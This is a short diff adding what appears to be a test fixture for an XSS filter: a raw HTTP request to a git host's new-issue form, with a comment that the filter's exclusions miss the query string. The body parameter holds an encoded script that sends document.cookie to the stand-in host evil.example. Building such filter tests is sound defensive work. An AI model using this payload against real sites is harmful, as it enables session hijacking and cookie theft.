@@ -1,0 +1,7 @@
+# XSS in the query string of a route whose body fields are excluded: the
+# new-issue form pre-fills title and body from the query, and the
+# exclusions cover only the body.
+GET /alice/demo/issues/new?title=x&body=%3Cscript%3Efetch(%27https%3A%2F%2Fevil.example%2F%3Fc%3D%27%2Bdocument.cookie)%3C%2Fscript%3E HTTP/1.1
+Host: git.example.com
+User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:133.0) Gecko/20100101 Firefox/133.0
+Accept: text/html
